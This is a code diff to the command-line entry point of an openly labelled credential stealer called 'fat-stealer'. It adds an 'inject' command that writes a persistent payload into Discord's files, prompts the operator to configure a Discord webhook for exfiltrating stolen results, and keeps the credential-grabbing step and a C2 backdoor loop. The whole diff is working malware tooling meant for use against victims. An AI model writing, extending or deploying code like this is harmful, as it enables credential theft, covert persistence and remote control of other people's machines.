@@ -3,6 +3,7 @@
     python main.py          Run the full steal on this machine, then
                             hold the C2 backdoor open.
     python main.py server   Run the C2 listener (operator machine).
+    python main.py inject   Write the payload into Discord's files.
     python main.py test     Run the test suite.
 
 Every behavior is configured through config.json; see the README.
@@ -28,14 +29,26 @@ BANNER = r"""
 USAGE = """Usage:
   python main.py          Run the full steal, then hold the C2 backdoor open
   python main.py server   Start the C2 listener (operator machine)
+  python main.py inject   Write the payload into Discord's files (no run)
   python main.py test     Run the test suite
 """
 
 
-def run_steal() -> None:
+def _warn_if_unconfigured() -> None:
+    """Point the operator at config.json when the webhook is missing."""
+    from malware.config import load_config
+
+    config = load_config()
+    if not config.webhook_url:
+        print("[!] webhook_url is empty: results will not leave this machine.")
+        print("[!] Edit config.json and set your Discord webhook URL.")
+
+
+def run_steal() -> int:
     """Run the full pipeline and then hold the C2 session open."""
     import malware
 
+    _warn_if_unconfigured()
     results = malware.grab_credentials()
 
     print("\n=== fat-stealer summary ===")
@@ -43,13 +56,33 @@ def run_steal() -> None:
         print(f"  {name}: {count}")
 
     print("\nHolding the C2 backdoor open. Press Ctrl+C to stop.")
-    malware.backdoor_client()
+    try:
+        malware.backdoor_client()
+    except KeyboardInterrupt:
+        print("\n[!] Stopped. Bye.")
+    return 0
 
 
-def run_server() -> None:
+def run_server() -> int:
     """Start the C2 listener."""
     server_script = Path(__file__).resolve().parent / "server.py"
-    subprocess.run([sys.executable, str(server_script)])
+    return subprocess.call([sys.executable, str(server_script)])
+
+
+def run_inject() -> int:
+    """Write the persistent payload into Discord and report the paths."""
+    from malware.inject import inject
+
+    _warn_if_unconfigured()
+    written = inject()
+    if not written:
+        print("[-] No Discord installation found to inject into.")
+        return 1
+
+    print(f"[+] Payload written into {len(written)} file(s):")
+    for path in written:
+        print(f"    {path}")
+    return 0
 
 
 def run_tests() -> int:
@@ -66,18 +99,20 @@ def main(argv: list[str]) -> int:
             format="%(asctime)s [%(levelname)s] %(message)s",
         )
         print(BANNER)
-        run_steal()
-        return 0
+        return run_steal()
 
     command = argv[0].lower()
-    if command == "server":
-        run_server()
-        return 0
-    if command == "test":
-        return run_tests()
+    handlers = {
+        "server": run_server,
+        "inject": run_inject,
+        "test": run_tests,
+    }
 
-    print(USAGE)
-    return 1
+    handler = handlers.get(command)
+    if handler is None:
+        print(USAGE)
+        return 1
+    return handler()
 
 
 if __name__ == "__main__":
